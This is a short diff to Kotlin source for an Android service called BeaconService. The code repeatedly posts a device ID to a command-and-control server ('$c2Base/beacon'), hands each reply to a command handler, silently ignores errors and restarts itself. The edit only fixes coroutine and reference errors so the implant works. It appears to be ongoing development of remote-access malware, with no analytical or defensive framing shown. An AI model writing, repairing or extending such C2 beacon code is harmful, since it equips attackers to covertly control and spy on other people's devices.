@@ -34,7 +34,7 @@ class BeaconService : Service() {
         return START_STICKY
     }
 
-    private suspend fun loop() {
+    private suspend fun CoroutineScope.loop() {
         while (isActive) {
             try {
                 val body = JSONObject().apply {
@@ -44,7 +44,7 @@ class BeaconService : Service() {
                 val req = Request.Builder().url("$c2Base/beacon").post(body.toString().toRequestBody(json)).build()
                 http.newCall(req).execute().use { r ->
                     val resp = r.body?.string() ?: ""
-                    CmdHandler(this, http, json, c2Base, deviceId).handle(resp)
+                    CmdHandler(this@BeaconService, http, json, c2Base, deviceId).handle(resp)
                 }
             } catch (e: Exception) { }
             delay(30_000)
